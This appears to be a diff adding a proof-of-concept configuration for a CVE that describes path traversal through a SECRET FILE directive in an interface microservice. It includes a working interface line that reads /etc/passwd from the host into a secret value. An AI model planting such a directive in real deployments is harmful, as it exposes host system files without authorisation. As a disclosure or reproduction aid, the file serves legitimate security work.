@@ -1,0 +1,5 @@
+# CVE-2026-147526 - SECRET FILE directive path traversal.
+# When the interface microservice starts, Secrets#setup runs File.read on the
+# SECRET FILE path with no validation, so it reads any host file as a secret value.
+INTERFACE PWNSECRET_INT tcpip_client_interface.rb 127.0.0.1 39999 39999 5.0 nil BURST
+  SECRET FILE LEAK /etc/passwd LEAK_ENV
